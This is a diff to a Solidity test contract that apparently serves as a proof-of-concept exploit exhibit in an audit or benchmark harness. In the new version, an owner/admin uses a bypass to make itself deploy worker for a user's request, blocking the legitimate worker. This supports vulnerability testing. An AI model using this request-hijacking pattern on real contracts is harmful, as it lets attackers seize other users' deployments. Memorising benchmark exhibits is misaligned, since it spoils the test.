@@ -1,51 +1,59 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+import "../MockERC20.sol";
 
 contract Exploit_446_L08_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        address attacker = address(0xA77AC);
-        address victim1 = address(0x1111);
-        address victim2 = address(0x2222);
-        address worker1 = address(0x3333);
-        address worker2 = address(0x4444);
-        _attacker(attacker);
+        // Setup payment token
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(victim1);
-        blueprint.addWhitelistAddress(victim2);
-        nft.mint(victim1, 1);
-        nft.mint(victim2, 2);
+        address user = address(0xBEEF);
+        mockToken.mint(user, 1000e18);
+        vm.prank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        bytes32 pidA = bytes32(uint256(1));
-        bytes32 pidB = bytes32(uint256(2));
-        bytes32 reqA = _createWhitelistRequest(victim1, pidA, 1);
-        bytes32 reqB = _createWhitelistRequest(victim2, pidB, 2);
+        // Create two issued deployment requests
+        bytes32 projectId1 = keccak256("project1");
+        bytes32 projectId2 = keccak256("project2");
+        vm.prank(user);
+        bytes32 req1 = blueprint.createAgentWithToken(projectId1, "proposal1", address(0), "url", address(mockToken));
+        vm.prank(user);
+        bytes32 req2 = blueprint.createAgentWithToken(projectId2, "proposal2", address(0), "url", address(mockToken));
 
-        bytes memory dataA = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA);
-        vm.prank(worker1);
-        bool okBefore = _probe("workerPickup", address(blueprint), dataA);
-        assertTrue(okBefore, "legitimate pickup before attack failed");
+        // Register attacker (owner/admin)
+        _attacker(address(this));
 
-        bytes memory dataB = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB);
-        vm.prank(attacker);
-        bool okBypass = _bypass("nonWorkerPicksUpWhitelistRequest", address(blueprint), dataB);
-        assertTrue(okBypass, "attacker pickup bypass failed");
-        (, address deployWorker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(deployWorker, attacker, "attacker did not become worker");
+        // Probe before: legitimate worker picks up req1
+        address worker = address(0xCAFE);
+        vm.prank(worker);
+        bool okBefore = _probe(
+            "pickup",
+            address(blueprint),
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, projectId1, req1)
+        );
+        assertTrue(okBefore, "legit pickup before failed");
 
-        vm.prank(worker2);
-        bool okAfter = _probe("workerPickup", address(blueprint), dataB);
-        assertFalse(okAfter, "legitimate pickup after attack should revert");
-    }
+        // Attack: owner/admin picks up req2 via bypass
+        bytes memory data = abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, projectId2, req2);
+        bool ok = _bypass("adminPickup", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
 
-    function _createWhitelistRequest(address victim, bytes32 pid, uint256 tokenId) private returns (bytes32) {
-        vm.prank(victim);
-        return blueprint.createAgentWithWhitelistUsers(pid, "proposal", address(0), "server", tokenId);
+        // Assert forbidden effect: owner is now the deploy worker
+        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(deployWorker, address(this), "attacker not set as worker");
+
+        // Probe after: legitimate worker tries to pick up fresh req2 -> must revert
+        vm.prank(worker);
+        bool okAfter = _probe(
+            "pickup",
+            address(blueprint),
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, projectId2, req2)
+        );
+        assertFalse(okAfter, "legit pickup after succeeded");
     }
 }
